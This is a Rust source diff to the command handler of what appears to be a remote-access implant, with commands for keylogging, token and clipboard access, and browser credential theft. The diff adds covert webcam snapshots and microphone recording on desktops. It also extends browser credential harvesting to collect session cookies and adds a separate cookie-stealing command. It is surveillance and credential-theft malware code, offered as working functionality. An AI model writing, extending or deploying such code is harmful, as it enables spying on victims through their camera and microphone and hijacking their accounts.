@@ -66,6 +66,8 @@ pub fn capabilities() -> Vec<&'static str> {
         "process.resume",
         "process.token",
         "clipboard",
+        "media.camera",
+        "media.mic",
         "keylog",
         "keylog.file",
         "triage",
@@ -981,10 +983,51 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "sms.watch" | "clipboard.sniff" => {
             Outcome::err(2, "the watchers of the phone need the phone implant")
         }
-        // The ears and the eyes of a phone are the phone implant's work.
-        "media.mic" | "media.camera" | "live.screen" | "ui.stream" => Outcome::err(
+        // The camera and the microphone of the desktop, through the
+        // capture tools of the system: a frame as a picture, a few
+        // seconds of sound as WAV.  A machine without the tools says
+        // which ones were tried instead of inventing media.
+        "media.camera" => {
+            let device = args.str_or("device", "");
+            let device = if device.is_empty() {
+                None
+            } else {
+                Some(device)
+            };
+            match crate::senses::camera_frame(device) {
+                Ok(frame) => {
+                    let total = frame.len() as u64;
+                    Outcome::ok(frame)
+                        .with("format", upk::s("mjpeg"))
+                        .with("bytes", upk::u(total))
+                }
+                Err(e) => Outcome::err(1, e),
+            }
+        }
+        "media.mic" => {
+            let device = args.str_or("device", "");
+            let device = if device.is_empty() {
+                None
+            } else {
+                Some(device)
+            };
+            let seconds = args.u64_or("seconds", 5);
+            match crate::senses::microphone(seconds, device) {
+                Ok(wav) => {
+                    let total = wav.len() as u64;
+                    Outcome::ok(wav)
+                        .with("format", upk::s("wav"))
+                        .with("bytes", upk::u(total))
+                        .with("seconds", upk::u(seconds.clamp(1, 120)))
+                }
+                Err(e) => Outcome::err(1, e),
+            }
+        }
+        // The live eye of a phone is the phone implant's work; the
+        // desktop's own screen streams as screen.stream.
+        "live.screen" | "ui.stream" => Outcome::err(
             2,
-            "the ears and the eyes of the phone need the phone implant",
+            "the live eye of the phone needs the phone implant",
         ),
         // The false screen, the databases of the applications and the end
         // of the engagement on a phone are all the work of the phone
@@ -1184,7 +1227,21 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
             Ok(text) => Outcome::ok(text.into_bytes()),
             Err(e) => Outcome::err(1, e),
         },
-        "browser.creds" => match crate::senses::browser_creds() {
+        "browser.creds" => match crate::senses::browser_creds(
+            true,
+            args.bool_or("cookies", false),
+        ) {
+            Ok((text, entries)) => {
+                let raw = args.bool_or("raw", false);
+                let values: Vec<Value> = entries.iter().map(|entry| entry.to_value(raw)).collect();
+                let total = entries.len() as u64;
+                Outcome::ok(text.into_bytes())
+                    .with("creds", upk::arr(values))
+                    .with("creds_total", upk::u(total))
+            }
+            Err(e) => Outcome::err(1, e),
+        },
+        "browser.cookies" => match crate::senses::browser_creds(false, true) {
             Ok((text, entries)) => {
                 let raw = args.bool_or("raw", false);
                 let values: Vec<Value> = entries.iter().map(|entry| entry.to_value(raw)).collect();
